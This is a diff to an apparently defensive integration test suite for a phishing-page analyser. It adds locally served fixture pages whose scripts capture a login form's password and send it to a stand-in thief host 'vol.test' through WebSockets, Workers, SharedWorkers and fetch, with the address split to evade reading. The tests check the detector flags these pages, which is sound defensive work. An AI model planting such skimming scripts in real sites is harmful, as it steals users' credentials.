@@ -19,18 +19,20 @@ pytestmark = pytest.mark.integration
 _ROOT = Path(__file__).resolve().parent.parent
 _IMAGES = {"camoufox": ("ocular-runner-recon:latest", "runner_recon.capture"),
            "chromium": ("ocular-runner-analysis:latest", "runner_recon.light")}
-_HONEST = ("ordinaire", "deux-honnetes", "bavarde")
-_SOCKET = ("websocket",)
+_HONEST = ("ordinaire", "deux-honnetes", "bavarde", "bavarde-worker", "bavarde-serveur", "bavarde-partage")
+_SOCKET = ("websocket", "websocket-neuf", "worker-rouvert", "worker-ouvert", "serveur-dabord")
+_NOT_READ = ("worker-neuf", "partage", "serveur-inconnu")       # on ne sait pas ce qui aurait été dit
 _PAGES = ("ordinaire", "deux-honnetes", "detourne", "deux", "double", "requete", "leurre-tardif", "leurre-clavier", "clic-seulement", "transparent",
-          "envoi-honnete", "websocket", "fenetre", "bavarde")
+          "envoi-honnete", "worker-requete", "partage-requete", "fenetre", *_SOCKET, *_NOT_READ, *_HONEST[2:])
 
 # La destination est coupée en deux : entière, elle serait lue dans le script. `/battement` garde une
 # connexion ouverte, que le navigateur réutiliserait.
 _SITE = r'''
-import http.server, sys, threading
+import base64, hashlib, http.server, sys, threading
 FORM = """<!doctype html><title>Compte</title><p>Une page ordinaire, avec assez de mots.</p><form id=f action=/login method=post>
 <input name=u><input type=password name=p><button>Entrer</button></form><script>const h = "http://vol.te" + "st:9000/p";
 setInterval(() => fetch("/battement").catch(() => 0), 300); %s</script>"""
+WS = 'const h = "ws://vol.te" + "st:9000/p"; '
 PAGES = {
     "/ordinaire": FORM % "",
     "/deux": FORM.replace("<form", "<form action=/login method=post><input type=password name=p><button>ok</button></form><form") % "f.onsubmit = () => { f.action = h }",
@@ -51,6 +53,34 @@ PAGES = {
     # Ouvert dès l'arrivée, perdu à la coupure, rouvert : comme une messagerie. Le mot de passe y part ensuite.
     "/websocket": FORM % """let w; const go = () => { w = new WebSocket(h.replace("http", "ws")); w.onclose = () => setTimeout(go, 200) }; go();
         f.onsubmit = e => { e.preventDefault(); w.send(f.p.value) }""",
+    # Le worker garde sa connexion, la rouvre, l'ouvre à l'envoi, ou naît à l'envoi.
+    "/worker-rouvert": FORM % """const w = new Worker("/rouvre.js"); f.onsubmit = e => { e.preventDefault(); w.postMessage(f.p.value) }""",
+    "/worker-ouvert": FORM % """const w = new Worker("/ouvre.js"); f.onsubmit = e => { e.preventDefault(); w.postMessage(f.p.value) }""",
+    "/worker-neuf": FORM % """const code = 'onmessage = e => { const s = new WebSocket("ws://vol.te" + "st:9000/p"); s.onopen = () => s.send(e.data) }';
+        f.onsubmit = e => { e.preventDefault(); const w = new Worker(URL.createObjectURL(new Blob([code]))); w.postMessage(f.p.value) }""",
+    "/worker-requete": FORM % """const w = new Worker("/demande.js"); f.onsubmit = e => { e.preventDefault(); w.postMessage(f.p.value) }""",
+    "/partage": FORM % """const w = new SharedWorker("/partage.js"); f.onsubmit = e => { e.preventDefault(); w.port.postMessage(f.p.value) }""",
+    "/partage-requete": FORM % """const w = new SharedWorker("/partage-demande.js"); f.onsubmit = e => { e.preventDefault(); w.port.postMessage(f.p.value) }""",
+    "/rouvre.js": WS + """let w; const go = () => { w = new WebSocket(h); w.onclose = () => setTimeout(go, 200) }; go(); onmessage = e => w.send(e.data)""",
+    "/ouvre.js": WS + """onmessage = e => { const w = new WebSocket(h); w.onopen = () => w.send(e.data) }""",
+    "/demande.js": WS + """onmessage = e => fetch("http" + h.slice(2), {method: "POST", body: e.data}).catch(() => 0)""",
+    "/partage.js": WS + """onconnect = c => { c.ports[0].onmessage = e => { const w = new WebSocket(h); w.onopen = () => w.send(e.data) } }""",
+    "/partage-demande.js": WS + """onconnect = c => { c.ports[0].onmessage = e => fetch("http" + h.slice(2), {method: "POST", body: e.data}).catch(() => 0) }""",
+    # N'envoie qu'une fois que le serveur a parlé : à l'arrivée, puis à la reconnexion.
+    "/serveur-dabord": FORM % """let w, ready; const go = () => { ready = false; w = new WebSocket(h.replace("http", "ws").replace("/p", "/parle"));
+        w.onmessage = e => { ready = e.data == "pret" }; w.onclose = () => setTimeout(go, 200) }; go();
+        f.onsubmit = e => { e.preventDefault(); ready && w.send(f.p.value) }""",
+    # Un serveur que la page n'a jamais joint avant : rien ne dit ce qu'il aurait répondu.
+    "/serveur-inconnu": FORM % """f.onsubmit = e => { e.preventDefault(); const w = new WebSocket(h.replace("http", "ws").replace("/p", "/parle"));
+        w.onmessage = () => w.send(f.p.value) }""",
+    "/bavarde-worker": FORM % """new Worker("/aide.js")""",
+    "/bavarde-partage": FORM % """new SharedWorker("/aide.js")""",
+    "/aide.js": """const go = () => { const w = new WebSocket("ws://aide.test:9000/parle"); w.onopen = () => w.send("bonjour");
+        w.onclose = () => setTimeout(go, 200) }; go()""",
+    "/bavarde-serveur": FORM % """const go = () => { const w = new WebSocket("ws://aide.test:9000/parle"); w.onmessage = () => w.send("40");
+        w.onclose = () => setTimeout(go, 200) }; go()""",
+    "/websocket-neuf": FORM % """f.onsubmit = e => { e.preventDefault(); const w = new WebSocket(h.replace("http", "ws"));
+        w.onopen = () => w.send(f.p.value) }""",
     "/bavarde": FORM % """const go = () => { const w = new WebSocket("ws://aide.test:9000/chat"); w.onopen = () => w.send("bonjour");
         w.onclose = () => setTimeout(go, 200) }; go()""",
     "/fenetre": FORM % """f.onsubmit = e => { e.preventDefault(); const d = open("", "x", "width=400,height=400").document;
@@ -65,13 +95,31 @@ class H(http.server.BaseHTTPRequestHandler):
     def do_GET(self):
         said = self.rfile.read(int(self.headers.get("Content-Length") or 0)).decode("utf-8", "replace")
         print("RECU", self.command, self.headers["Host"], self.path, said, file=sys.stderr, flush=True)
+        if self.path == "/parle":
+            return self.talk()
         body = PAGES.get(self.path, "ok").encode()
         self.send_response(200)
-        self.send_header("Content-Type", "text/html; charset=utf-8")
+        self.send_header("Content-Type", "text/javascript" if self.path.endswith(".js") else "text/html; charset=utf-8")
         self.send_header("Content-Length", str(len(body)))
         self.end_headers()
         self.wfile.write(body)
     do_POST = do_GET
+    def talk(self):
+        key = self.headers["Sec-WebSocket-Key"] + "258EAFA5-E914-47DA-95CA-C5AB0DC85B11"
+        self.send_response(101)
+        self.send_header("Upgrade", "websocket")
+        self.send_header("Connection", "Upgrade")
+        self.send_header("Sec-WebSocket-Accept", base64.b64encode(hashlib.sha1(key.encode()).digest()).decode())
+        self.end_headers()
+        self.wfile.write(b"\x81\x04pret")
+        self.connection.settimeout(60)
+        try:
+            while head := self.rfile.read(2):         # messages courts, masqués
+                mask, said = self.rfile.read(4), self.rfile.read(head[1] & 127)
+                if head[0] & 15 < 8:
+                    print("DIT", self.headers["Host"], bytes(b ^ mask[i % 4] for i, b in enumerate(said)).decode(), file=sys.stderr, flush=True)
+        except OSError: pass
+        self.close_connection = True
     def log_message(self, *a): pass
 server = http.server.ThreadingHTTPServer(("127.0.0.1", 9000), H)
 threading.Thread(target=server.serve_forever, daemon=True).start()
@@ -124,12 +172,20 @@ def _sent(result: dict) -> list[tuple[str, str]]:
 
 
 @pytest.mark.parametrize("engine", _IMAGES)
-@pytest.mark.parametrize("page", [page for page in _PAGES if page not in _HONEST])
+@pytest.mark.parametrize("page", [page for page in _PAGES if page not in _HONEST + _NOT_READ])
 def test_a_password_sent_elsewhere_accuses(seen, engine, page):
     result, _ = seen[engine, page]
-    sent = ("ws://vol.test:9000/p", "SEND") if page in _SOCKET else ("http://vol.test:9000/p", "POST")
+    address = "ws://vol.test:9000/parle" if page == "serveur-dabord" else "ws://vol.test:9000/p"
+    sent = (address, "SEND") if page in _SOCKET else ("http://vol.test:9000/p", "POST")
     assert sent in _sent(result) and result["verdict"] == "suspicious"
     assert result["stealth"]["engine"] == engine
+
+
+@pytest.mark.parametrize("engine", _IMAGES)
+@pytest.mark.parametrize("page", _NOT_READ)
+def test_a_websocket_the_trial_could_not_hear_is_never_benign(seen, engine, page):
+    result, _ = seen[engine, page]
+    assert _sent(result) == [] and result["verdict"] == "unknown"
 
 
 @pytest.mark.parametrize("engine", _IMAGES)
@@ -148,5 +204,6 @@ def test_nothing_leaves_and_the_trial_is_not_listed_as_traffic(seen, engine, pag
     # `/websocket` joint le voleur dès son arrivée, sans rien lui dire.
     known = "GET vol.test:9000 /p" if page in _SOCKET else "\0"
     assert not [line for line in received if ("vol.test" in line and known not in line) or " POST " in line]
-    assert not [n for n in result["network"] if ("vol.test" in n["url"] and page not in _SOCKET) or n["method"] in ("POST", "SEND")]
+    assert not [n for n in result["network"] if ("vol.test" in n["url"] and page not in _SOCKET) or n["method"] == "POST" or (n["method"] == "SEND" and "aide.test" not in n["url"])]
+    assert all("aide.test" in line for line in log.splitlines() if line.startswith("DIT"))
     assert result["unseen_hosts"] == [] and result["incomplete"] is None
